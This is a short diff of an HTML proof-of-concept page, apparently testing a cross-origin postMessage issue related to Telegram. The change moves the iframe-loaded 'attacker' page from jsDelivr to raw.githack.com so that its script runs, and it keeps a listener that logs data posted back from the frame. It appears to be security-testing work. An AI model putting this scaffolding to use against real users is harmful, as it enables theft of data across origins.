@@ -22,8 +22,9 @@
 <iframe id="f"></iframe>
 <script>
 // === UBAH INI bila nama repo berubah ===
-// Page B (origin penyerang) disajikan via jsDelivr dari repo yang sama.
-var B_URL = "https://cdn.jsdelivr.net/gh/muchlisnor/telegram-postevent-test@main/attacker-b.html";
+// Page B (origin penyerang) disajikan via raw.githack.com dari repo yang sama.
+// jsDelivr TIDAK bisa: dia menyajikan .html sebagai text/plain, jadi iframe cuma menampilkan source code dan JS tidak pernah jalan.
+var B_URL = "https://raw.githack.com/muchlisnor/telegram-postevent-test/main/attacker-b.html";
 // =========================================
 function log(t){ document.getElementById('status').textContent = t; }
 (function(){
@@ -60,6 +61,3 @@ window.addEventListener('message', function(e){
     log("P2 HASIL dari iframe (" + e.data.origin + "):\n" + e.data.text);
   }
 });
-</script>
-</body>
-</html>
